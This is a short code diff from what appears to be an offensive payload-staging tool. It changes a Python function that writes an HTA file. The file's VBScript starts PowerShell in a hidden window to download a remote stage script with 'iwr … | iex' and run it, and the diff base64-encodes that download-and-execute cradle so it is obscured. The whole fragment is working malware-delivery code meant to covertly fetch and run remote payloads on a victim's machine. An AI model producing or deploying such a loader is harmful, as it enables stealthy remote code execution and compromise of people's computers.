@@ -666,18 +666,23 @@ def _current_stage1_url(cradle_text):
 
 
 def _write_stage1_hta(url, needs_stage0):
-    """Serve stage1.hta: a VBScript wrapper that runs the PowerShell cradle via mshta."""
+    """Serve stage1.hta: a VBScript wrapper that runs the PowerShell cradle via mshta.
+
+    Uses -EncodedCommand so the pipe in ``iwr … | iex`` is not
+    interpreted by cmd.exe when WScript.Shell.Run invokes PowerShell.
+    """
     if needs_stage0:
         download_url = url.replace('stage1.ps1', 'stage0.ps1')
     else:
         download_url = url
     cmd = f'iwr {download_url} -useb | iex'
+    enc = base64.b64encode(cmd.encode('utf-16-le')).decode()
     hta = (
         '<html>\n<head>\n'
         '<HTA:APPLICATION ID="ttx" SHOWINTASKBAR="no" WINDOWSTATE="minimize" />\n'
         '</head>\n<body>\n'
         '<script language="VBScript">\n'
-        f'CreateObject("WScript.Shell").Run "powershell -w hidden -c ""{cmd}""", 0, False\n'
+        f'CreateObject("WScript.Shell").Run "powershell -w hidden -enc {enc}", 0, False\n'
         'window.close()\n'
         '</script>\n</body>\n</html>\n'
     )
